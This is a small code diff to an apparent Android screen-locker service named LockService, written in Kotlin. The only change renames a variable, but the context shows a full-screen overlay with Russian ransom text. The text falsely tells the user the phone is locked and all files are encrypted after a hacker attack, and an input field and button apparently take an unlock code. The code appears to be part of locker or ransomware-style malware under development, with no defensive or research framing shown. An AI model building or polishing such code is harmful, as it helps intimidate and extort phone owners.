@@ -47,8 +47,8 @@ class LockService : Service() {
             gravity = Gravity.CENTER
         }
 
-        // Белый текст с описанием
-        val text = TextView(this).apply {
+        // Белый текст с описанием (переменная переименована в tvText)
+        val tvText = TextView(this).apply {
             text = "Упс! Вы подверглись масштабной хакерской атаке.\n\n" +
                    "Ваш телефон заблокирован. Все файлы зашифрованы.\n" +
                    "Любые действия, связанные с попыткой обмануть систему,\n" +
@@ -83,7 +83,7 @@ class LockService : Service() {
             }
         }
 
-        root.addView(text)
+        root.addView(tvText)
         root.addView(input)
         root.addView(btn)
 
